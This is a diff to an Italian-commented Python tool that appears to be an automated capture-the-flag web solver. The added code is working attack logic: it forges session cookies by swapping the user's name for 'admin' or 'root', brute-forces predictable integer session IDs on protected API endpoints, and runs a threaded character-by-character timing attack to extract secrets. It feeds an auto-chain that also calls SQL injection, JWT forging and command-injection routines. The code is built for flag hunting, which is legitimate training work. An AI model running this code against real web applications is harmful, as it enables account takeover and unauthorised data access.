@@ -33,6 +33,7 @@ import json
 import time
 import base64
 import string
+import random
 import hmac
 import socket
 import hashlib
@@ -165,12 +166,17 @@ INJ_PAYLOADS = [
 ]
 
 
+_SHOWN = set()  # flag gia' stampate (dedup globale tra tutte le tecniche)
+
+
 def _grab(got):
     """Ritorna una funzione che cerca flag in un testo e le stampa una sola volta."""
     def grab(text, label):
-        for x in set(FLAG_RE.findall(text)) - got:
-            print(f"  [FLAG] {x}   (via {label})")
+        for x in set(FLAG_RE.findall(text)):
             got.add(x)
+            if x not in _SHOWN:
+                _SHOWN.add(x)
+                print(f"  [FLAG] {x}   (via {label})")
     return grab
 
 
@@ -559,19 +565,118 @@ def attack_json_cookie(start, got):
     return got
 
 
-def _fill_login(form, user, pw):
-    """Riempie un form: campi testo -> user, campi password -> pw, il resto
-    (hidden, submit/button) resta al suo valore cosi' viene inviato."""
+def _letters_cred():
+    """Credenziali di SOLE LETTERE: molti validator rifiutano le cifre
+    ('Caratteri invalidi'), es. CMA."""
+    return "cysec" + "".join(random.choice("abcdefghijklmnopqrstuvwxyz") for _ in range(6))
+
+
+def _cookie_views(v):
+    """Viste (testo, funzione_di_ricodifica) del valore di un cookie: in chiaro
+    e, se e' base64 di testo stampabile, anche decodificato."""
+    yield v, (lambda s: s)
+    try:
+        raw = b64d(v)
+        dec = raw.decode("utf-8") if isinstance(raw, bytes) else raw
+    except Exception:
+        return
+    if dec and dec != v and all(32 <= ord(ch) < 127 for ch in dec):
+        yield dec, (lambda s: base64.b64encode(s.encode()).decode().rstrip("="))
+
+
+def attack_identity_cookie(start, user, got):
+    """Cookie che contiene la NOSTRA identita' (es. base64 di '...-<username>'):
+    sostituisce lo username con 'admin' e rimanda. Pattern comune (CMA)."""
+    if not user:
+        return got
+    grab = _grab(got)
+    for c in list(_cj):
+        for dec, reenc in _cookie_views(c.value or ""):
+            if user not in dec:
+                continue
+            orig = c.value
+            for name in ("admin", "administrator", "root"):
+                c.value = reenc(dec.replace(user, name))
+                for path in ("", "home.php", "index.php", "admin.php", "dashboard.php",
+                             "profile.php", "account.php"):
+                    u = urllib.parse.urljoin(start, path)
+                    _, hh, bb, _ = http(u, note=f"cookie {c.name}: {user}->{name}")
+                    _scan_resp(grab, bb, hh, f"cookie {c.name}->{name}")
+                    if got:
+                        c.value = orig
+                        return got
+            c.value = orig
+    return got
+
+
+def attack_json_api(start, got):
+    """API JSON (nessun form HTML): se la root elenca endpoint register/login/...,
+    registra+logga via JSON; se il cookie di sessione e' un intero piccolo lo
+    brute-forza sugli endpoint protetti (session_id prevedibile -> IDOR). Es.
+    too-small-reminder: session_id dell'admin = numero basso."""
+    s, hh, bb, _ = http(start, note="root (api?)")
+    ct = hh.get("Content-Type", "") if hasattr(hh, "get") else ""
+    if "json" not in ct.lower() and not (bb or "").lstrip()[:1] in ("{", "["):
+        return got
+    paths = [p for p in dict.fromkeys(re.findall(r'["\']/([A-Za-z0-9_./-]*)["\']', bb or "")) if p]
+    log = next((p for p in paths if any(k in p for k in ("login", "signin", "auth"))), None)
+    if not log:
+        return got
+    grab = _grab(got)
+    user = _letters_cred()
+    body = json.dumps({"username": user, "password": "Password"}).encode()
+    hdr = {"Content-Type": "application/json"}
+    reg = next((p for p in paths if "regist" in p or "signup" in p), None)
+    if reg:
+        http(urllib.parse.urljoin(start, reg), data=body, headers=hdr, method="POST",
+             note="api register")
+    http(urllib.parse.urljoin(start, log), data=body, headers=hdr, method="POST",
+         note="api login")
+    prot = [p for p in paths if not any(k in p for k in
+            ("login", "regist", "logout", "signup", "signin"))] or ["admin"]
+    for c in list(_cj):
+        v = c.value or ""
+        if not re.fullmatch(r'\d{1,6}', v):
+            continue
+        hi = min(max(int(v) + 100, 2000), 4000)   # il nostro id da' la grandezza
+        orig = c.value
+        for i in range(hi + 1):
+            c.value = str(i)
+            for p in prot:
+                _, _, bb2, _ = http(urllib.parse.urljoin(start, p),
+                                    note=f"brute {c.name}={i}", timeout=5)
+                grab(bb2 or "", f"{c.name}={i} /{p}")
+                if got:
+                    c.value = orig
+                    return got
+        c.value = orig
+    return got
+
+
+def _fill_login(form, user, pw, keep=None):
+    """Riempie un form: campi testo -> user, campi password -> pw, il resto resta
+    al suo valore. Se il form ha PIU' bottoni submit (es. login+register nello
+    stesso form, come CMA) e 'keep' e' dato, invia solo il bottone che combacia
+    (altrimenti il server si confonde)."""
+    subs = [(n, val) for n, ty, val in form["fields"] if ty in ("submit", "button")]
+    drop = set()
+    if keep and len(subs) > 1:
+        match = [n for n, val in subs if any(k in (n + " " + val).lower() for k in keep)]
+        if match:                                  # tieni solo il submit giusto
+            drop = {n for n, _ in subs} - {match[0]}
     d = {}
     for n, ty, val in form["fields"]:
+        if n in drop:
+            continue
         d[n] = pw if ty == "password" else (user if ty in ("text", "email", "search",
                "tel", "url", "") else val)
     return d
 
 
 AUTHED = {}  # inventario dell'area riservata, se il login e' riuscito (per la guida)
+_LOGIN_USER = ""  # username con cui abbiamo registrato/loggato (per lo swap->admin)
 _AUTH_MARKERS = ("logout", "bilancio", "saldo", "carrello", "dashboard", "profil",
-                 "benvenut", "welcome", "shop", "esci", "account")
+                 "benvenut", "bentorn", "welcome", "shop", "esci", "account")
 
 
 def _authed(bb):
@@ -584,7 +689,9 @@ def _explore_authed(start, got):
     print("  [+] accesso riuscito: esploro e attacco l'area riservata")
     ainv = inventory(crawl(start)[0])            # ora vede shop/carrello/profilo/...
     AUTHED.clear(); AUTHED.update(ainv)          # la guida usera' questi form
-    attack_json_cookie(start, got)               # cookie gia' presenti (sessione: is_admin->1)
+    attack_identity_cookie(start, _LOGIN_USER, got)  # cookie con lo username -> 'admin' (CMA)
+    if not got:
+        attack_json_cookie(start, got)           # cookie gia' presenti (sessione: is_admin->1)
     # un form per volta: popola (es. aggiunge 1 item al carrello) e subito tampera il
     # cookie (prezzo->1) e fa checkout, prima che il carrello si riempia troppo.
     for ff in ainv["forms"]:
@@ -610,13 +717,16 @@ def attack_login_flow(start, inv, got):
               if sum(ty == "password" for _, ty, _ in f["fields"]) == 1] or pw_forms
     if not logins:
         return got
-    cred = "cysec" + format(int(time.time() * 1000) & 0xffffff, "06x")
+    global _LOGIN_USER
+    cred = _letters_cred()                        # solo lettere: evita 'Caratteri invalidi'
+    _LOGIN_USER = cred
     for f in inv["forms"]:                        # registra, se e' un form di signup
         npw = sum(1 for _, ty, _ in f["fields"] if ty == "password")
         txt = (f["action"] + " " + " ".join(n + v for n, ty, v in f["fields"]
                if ty in ("submit", "button"))).lower()
         if npw >= 2 or "regist" in txt or "signup" in txt or "sign up" in txt:
-            _, hh, bb, _ = _submit(f, _fill_login(f, cred, cred), "register")
+            data = _fill_login(f, cred, cred, keep=("regist", "signup", "arruol", "sign up"))
+            _, hh, bb, _ = _submit(f, data, "register")
             _scan_resp(grab, bb, hh, "register")
             if got:
                 return got
@@ -624,7 +734,8 @@ def attack_login_flow(start, inv, got):
                 return _explore_authed(start, got)
             break
     for f in logins:                              # login esplicito
-        _, hh, bb, _ = _submit(f, _fill_login(f, cred, cred), "login")
+        data = _fill_login(f, cred, cred, keep=("login", "signin", "log in", "accedi", "entra"))
+        _, hh, bb, _ = _submit(f, data, "login")
         _scan_resp(grab, bb, hh, "login")
         if got:
             return got
@@ -711,15 +822,19 @@ def _auto_solve(start, inv, pages, got):
                       lambda: attack_sqli(start, inv, got)),
                      ("login utente+password (anche registrazione)",
                       lambda: attack_login_flow(start, inv, got)),
+                     ("API JSON (register/login/admin, session_id prevedibile)",
+                      lambda: attack_json_api(start, got)),
                      ("scoperta path dai nomi del sito", lambda: discover_paths(start, pages, got)),
                      ("JWT", lambda: attack_jwt(start, got)),
-                     ("LFI / command injection", lambda: attack_inject(inv, got))):
+                     ("LFI / command injection", lambda: attack_inject(inv, got)),
+                     ("timing attack (confronto char-by-char)",
+                      lambda: attack_timing(start, inv, got))):
         if got:
             break
         print(f"  . {name} ...")
         fn()
-    print(f"\n  ==> {len(got)} flag trovate in automatico." if got
-          else "  nessuna flag in automatico: usa la guida sotto")
+    if not got:
+        print("  nessuna flag in automatico: usa la guida sotto")
     return got
 
 
@@ -1257,6 +1372,89 @@ def _b64url(raw):
     return base64.urlsafe_b64encode(raw).rstrip(b"=").decode()
 
 
+_TIMING_CHARS = (string.ascii_lowercase + string.digits + "_{}" +
+                 string.ascii_uppercase + "-!?")
+
+
+def _time_post(action, field, value, timeout=30):
+    """Invia un POST e ritorna quanti secondi ci ha messo (per il timing attack)."""
+    import urllib.request as _u
+    data = urllib.parse.urlencode({field: value}).encode()
+    t0 = time.time()
+    try:
+        _u.urlopen(_u.Request(action, data=data, headers={"User-Agent": "cysec"}),
+                   timeout=timeout).read()
+    except Exception:
+        pass
+    return time.time() - t0
+
+
+def timing_attack(action, field, length=None, chars=_TIMING_CHARS):
+    """Estrae un segreto char-per-char sfruttando il ritardo del server sui char
+    giusti (confronto char-by-char con usleep). Richieste CONCORRENTI per posizione
+    (il delay e' ~1s/char: senza parallelismo sarebbe lento). Ritorna il segreto."""
+    from concurrent.futures import ThreadPoolExecutor
+    def slowest(prefix, L, samples=3):
+        fill = "." * (L - len(prefix) - 1)
+        # piu' campioni per char, tengo il MINIMO: il jitter aggiunge solo tempo,
+        # il floor (k * 1s di usleep) e' pulito. Poi scelgo il char col minimo piu' alto.
+        def best_of(ch):
+            return min(_time_post(action, field, prefix + ch + fill) for _ in range(samples))
+        with ThreadPoolExecutor(max_workers=40) as ex:
+            times = list(zip(chars, ex.map(best_of, chars)))
+        return max(times, key=lambda x: x[1])            # (char, secondi)
+    lengths = [int(length)] if length else range(4, 17)
+    for L in lengths:
+        ch, sec = slowest("", L)                         # len giusta -> 1 char da' ~1s
+        if length is None and sec < 0.6:
+            continue                                     # len sbagliata: nessun ritardo
+        known = ch
+        print(f"  [timing] lunghezza {L}, primo char '{ch}' ({sec:.1f}s)")
+        for _ in range(L - 1):
+            ch, sec = slowest(known, L)
+            known += ch
+            print(f"  [timing] {known}")
+        return known
+    return None
+
+
+def attack_timing(start, inv, got):
+    """Ultima risorsa in auto: se c'e' un form con UN SOLO campo testo (niente
+    password), prova il timing attack. Se non c'e' oracle di timing, le sonde sulla
+    lunghezza tornano subito a vuoto (costo minimo)."""
+    for f in inv["forms"]:
+        texts = [n for n, ty, _ in f["fields"] if ty in ("text", "")]
+        if len(texts) == 1 and not any(ty == "password" for _, ty, _ in f["fields"]):
+            secret = timing_attack(f["action"], texts[0])
+            if secret:
+                _SHOWN.add(secret)
+                got.add(secret)
+                print(f"  [FLAG] {secret}   (via timing attack)")
+                return got
+    return got
+
+
+def t_timing(url=None, length=None, field=None):
+    """Timing attack su un form con confronto char-by-char (es. time-is-key)."""
+    url = url if url is not None else ask("URL: ")
+    if not re.match(r'^https?://', url):
+        url = "http://" + url
+    pages = crawl(url)[0]
+    forms = inventory(pages)["forms"]
+    f = forms[0] if forms else None
+    if f and field is None:
+        tf = [n for n, ty, _ in f["fields"] if ty in ("text", "")]
+        field = tf[0] if tf else None
+    action = f["action"] if f else url
+    field = field or "flag"
+    print(f"  attacco timing su {action}  (campo '{field}')")
+    secret = timing_attack(action, field, length)
+    if secret:
+        print(f"\n  [FLAG] {secret}   (via timing attack)")
+    else:
+        print("  nessun ritardo misurabile: forse non e' un confronto char-by-char")
+
+
 def t_jwt(tok=None):
     """Decodifica un JWT e lo riforgia: alg=none oppure HS256 con una chiave debole (Admin's secret)."""
     tok = tok if tok is not None else ask("Token JWT: ")
@@ -1455,6 +1653,7 @@ def t_auto(url=None):
     _cj.clear()
     SEEN.clear()
     AUTHED.clear()
+    _SHOWN.clear()
     print(f"\n=== {url}  (discovery...)")
     pages, flags, frags = crawl(url)
     if not pages:
@@ -1469,7 +1668,11 @@ def t_auto(url=None):
           f"segreti-JS: {len(inv['jshits'])}")
 
     if flags:
-        print(f"\n  [FLAG] trovata nel contenuto: {', '.join(flags)}   -> fatto")
+        for f in flags:
+            if f not in _SHOWN:
+                _SHOWN.add(f)
+                print(f"  [FLAG] {f}   (via contenuto)")
+        print("\n  -> fatto: flag trovata (qui sopra)")
         return
     print()
     if _auto_solve(url, inv, pages, set()):
@@ -1584,6 +1787,7 @@ TOOLS = [
     ("redir", "Catena di redirect (hop + Location)", t_redir),
     ("spider", "Spider same-origin (link, commenti, flag)", t_spider),
     ("req", "Replay/tamper richiesta (metodo, header, body)", t_req),
+    ("timing", "Timing attack (confronto char-by-char, es. time-is-key)", t_timing),
     ("jwt", "JWT: decodifica e riforgia (none / HS256)", t_jwt),
     ("cookie", "Cookie / Session / JWT", t_cookie),
     ("race", "Race Condition / Timing", t_race),
@@ -1670,8 +1874,7 @@ if __name__ == "__main__":
             name = sys.argv[1]
             # se il 1o argomento e' un URL (o host), analisi automatica diretta
             if name not in CLI and (re.match(r'^https?://', name) or "." in name or ":" in name):
-                t_auto(name)
-                dump_trace()
+                t_auto(name)   # il TRACE resta a parte: si vede col comando 't' nel menu
                 sys.exit(0)
             fn = CLI.get(name)
             if not fn:
